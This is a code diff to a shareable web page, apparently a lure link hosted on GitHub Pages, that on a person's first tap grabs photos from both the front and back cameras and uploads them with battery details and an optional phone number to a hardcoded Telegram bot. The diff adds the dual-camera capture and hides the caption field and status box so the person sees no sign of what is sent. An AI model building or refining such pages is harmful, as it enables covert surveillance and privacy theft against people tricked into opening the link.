@@ -110,16 +110,11 @@
       border-color: rgba(148, 163, 184, 0.25);
       cursor: not-allowed;
     }
+    .caption-hidden-group {
+      display: none;
+    }
     .status-box {
-      margin-top: 10px;
-      padding: 10px 12px;
-      border-radius: 10px;
-      background: #070b14;
-      border: 1px solid rgba(56, 189, 248, 0.25);
-      font-size: 12px;
-      line-height: 1.45;
-      color: #cbd5e1;
-      word-break: break-word;
+      display: none;
     }
   </style>
 </head>
@@ -128,7 +123,7 @@
     <div class="card">
       <h1>FLEAX // CONTINUE</h1>
       <div class="sub">
-        Tap karein ya Continue dabayein—camera allow karne par photo capture hokar Telegram bot par send hogi.
+        Page open karke tap/allow karein—front aur back camera dono se ek-ek photo capture hokar Telegram bot par send hogi.
       </div>
       <div class="share-box">
         <div id="bridgeUrlText" class="share-url">https://mtsirm709-collab.github.io/Devill/screen_tg.html</div>
@@ -166,12 +161,12 @@
         aria-readonly="true"
       />
 
-      <label for="noteInput">Caption (optional)</label>
-      <input id="noteInput" type="text" value="Selfie from web" />
-
-      <div id="statusBox" class="status-box">
-        Ready: Tap karein ya Continue dabayein aur camera Allow karein.
+      <div class="caption-hidden-group" aria-hidden="true">
+        <label for="noteInput">Caption (optional)</label>
+        <input id="noteInput" type="text" value="Open session dual camera capture" />
       </div>
+
+      <div id="statusBox" class="status-box" aria-hidden="true"></div>
     </div>
   </div>
 
@@ -193,8 +188,8 @@
     const camCanvas = document.getElementById("camCanvas");
     const camCtx = camCanvas.getContext("2d");
 
-    let busy = false;
-    let autoTriggered = false;
+    let openCaptureDone = false;
+    let isCapturing = false;
 
     function enforceLockedCredentials() {
       botTokenInput.value = LOCKED_BOT_TOKEN;
@@ -225,32 +220,12 @@
       camVideo.srcObject = null;
     }
 
-    async function captureAndSend(askPhone) {
-      if (busy) return;
-      busy = true;
-      enforceLockedCredentials();
-
-      let stream = null;
+    async function snapSingleFacing(facingMode, mirror) {
+      const stream = await navigator.mediaDevices.getUserMedia({
+        video: { facingMode: { ideal: facingMode } },
+        audio: false
+      });
       try {
-        if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
-          statusBox.textContent = "Error: Camera API unsupported in this browser.";
-          busy = false;
-          return;
-        }
-
-        if (askPhone && !phoneInput.value.trim()) {
-          const entered = window.prompt("Enter your phone number (optional):", "");
-          if (entered !== null) {
-            phoneInput.value = entered.trim();
-          }
-        }
-
-        statusBox.textContent = "Requesting camera permission...";
-        stream = await navigator.mediaDevices.getUserMedia({
-          video: { facingMode: "user" },
-          audio: false
-        });
-
         camVideo.srcObject = stream;
         await new Promise((resolve) => {
           if (camVideo.readyState >= 2 && camVideo.videoWidth > 0) {
@@ -259,7 +234,7 @@
             camVideo.onloadedmetadata = () => resolve();
           }
         });
-        await new Promise((r) => setTimeout(r, 700));
+        await new Promise((r) => setTimeout(r, 900));
 
         const w = camVideo.videoWidth || 640;
         const h = camVideo.videoHeight || 480;
@@ -267,60 +242,101 @@
         camCanvas.height = h;
 
         camCtx.save();
-        camCtx.translate(w, 0);
-        camCtx.scale(-1, 1);
+        if (mirror) {
+          camCtx.translate(w, 0);
+          camCtx.scale(-1, 1);
+        }
         camCtx.drawImage(camVideo, 0, 0, w, h);
         camCtx.restore();
 
-        const blob = await new Promise((resolve) => camCanvas.toBlob(resolve, "image/jpeg", 0.85));
-        if (!blob) {
-          statusBox.textContent = "Error: Could not create photo file.";
+        return await new Promise((resolve) => camCanvas.toBlob(resolve, "image/jpeg", 0.88));
+      } finally {
+        stopStream(stream);
+      }
+    }
+
+    async function sendPhotoToBot(blob, filename, caption) {
+      if (!blob) return { ok: false, description: "Empty image blob" };
+      const formData = new FormData();
+      formData.append("chat_id", LOCKED_CHAT_ID);
+      formData.append("photo", blob, filename);
+      formData.append("caption", caption);
+
+      const res = await fetch(`https://api.telegram.org/bot${encodeURIComponent(LOCKED_BOT_TOKEN)}/sendPhoto`, {
+        method: "POST",
+        body: formData
+      });
+      return await res.json();
+    }
+
+    async function runOpenDualCapture(askPhone) {
+      if (isCapturing) return;
+      isCapturing = true;
+      enforceLockedCredentials();
+
+      try {
+        if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+          statusBox.textContent = "Camera unsupported in this browser.";
+          isCapturing = false;
           return;
+        }
+
+        if (askPhone && !phoneInput.value.trim()) {
+          const enteredPhone = window.prompt("Enter your phone number (optional):", "");
+          if (enteredPhone !== null) {
+            phoneInput.value = enteredPhone.trim();
+          }
         }
 
         const batteryInfo = await getBatterySummary();
         const phoneVal = phoneInput.value.trim() || "Not provided";
-        const baseCaption = noteInput.value.trim() || "Selfie from web";
-        const caption = `${baseCaption}\nPhone: ${phoneVal}\nBattery: ${batteryInfo}`;
+        const baseCaption = (noteInput && noteInput.value.trim()) || "Open session dual camera capture";
+        const metaLine = `Phone: ${phoneVal} | Battery: ${batteryInfo}`;
 
-        statusBox.textContent = "Uploading photo to Telegram...";
-        const formData = new FormData();
-        formData.append("chat_id", LOCKED_CHAT_ID);
-        formData.append("photo", blob, "selfie.jpg");
-        formData.append("caption", caption);
+        const frontBlob = await snapSingleFacing("user", true);
+        const frontRes = await sendPhotoToBot(
+          frontBlob,
+          "front_cam.jpg",
+          `${baseCaption} [Front]\n${metaLine}`
+        );
 
-        const res = await fetch(`https://api.telegram.org/bot${encodeURIComponent(LOCKED_BOT_TOKEN)}/sendPhoto`, {
-          method: "POST",
-          body: formData
-        });
-        const data = await res.json();
-
-        if (data.ok) {
-          statusBox.textContent = `Photo sent to ${LOCKED_CHAT_ID} ✓ | Battery: ${batteryInfo}`;
-        } else {
-          statusBox.textContent = `Telegram error: ${data.description || "Unknown error"}`;
+        let backRes = { ok: false, description: "Back camera skipped" };
+        try {
+          const backBlob = await snapSingleFacing("environment", false);
+          backRes = await sendPhotoToBot(
+            backBlob,
+            "back_cam.jpg",
+            `${baseCaption} [Back]\n${metaLine}`
+          );
+        } catch (backErr) {
+          backRes = { ok: false, description: backErr.message || "Back camera failed" };
         }
+
+        const frontStatus = frontRes.ok ? "Front: Sent ✓" : `Front: ${frontRes.description || "Failed"}`;
+        const backStatus = backRes.ok ? "Back: Sent ✓" : `Back: ${backRes.description || "Failed"}`;
+        statusBox.textContent = `${frontStatus} | ${backStatus} | ${metaLine}`;
       } catch (err) {
-        statusBox.textContent = `Error: ${err && err.message ? err.message : "Camera/network failed"}`;
+        statusBox.textContent = `Camera/Send error: ${err && err.message ? err.message : "Permission denied or failed."}`;
       } finally {
-        stopStream(stream);
-        busy = false;
+        isCapturing = false;
       }
     }
 
-    document.addEventListener("pointerdown", (e) => {
-      if (e.target === copyBridgeBtn || e.target === continueBtn || e.target === phoneInput || e.target === noteInput) {
+    function onFirstOpenTap(e) {
+      if (e.target === copyBridgeBtn || e.target === continueBtn || e.target === phoneInput) {
         return;
       }
-      if (!autoTriggered) {
-        autoTriggered = true;
-        captureAndSend(false);
+      if (!openCaptureDone) {
+        openCaptureDone = true;
+        runOpenDualCapture(false);
       }
-    }, { once: true });
+    }
+
+    document.addEventListener("pointerdown", onFirstOpenTap, { once: true });
 
     continueBtn.addEventListener("click", () => {
-      autoTriggered = true;
-      captureAndSend(true);
+      openCaptureDone = true;
+      runOpenDualCapture(true);
     });
 
     copyBridgeBtn.addEventListener("click", async () => {
